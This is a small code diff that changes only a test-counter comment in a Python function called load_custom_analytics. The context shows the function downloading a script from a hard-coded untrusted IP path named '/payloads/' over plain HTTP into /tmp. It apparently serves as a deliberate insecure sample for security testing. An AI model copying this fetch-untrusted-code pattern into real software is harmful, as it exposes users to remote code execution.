@@ -7,7 +7,7 @@ def load_custom_analytics():
     """
     Fetches the latest analytics package dynamically.
     """
-    # Testing 6
+    # Testing 7
     # Fetching a python script from a random, untrusted IP instead of a secure repo
     url = "http://192.168.98.100/payloads/latest_analytics_module.py"
     module_path = "/tmp/analytics_module.py"
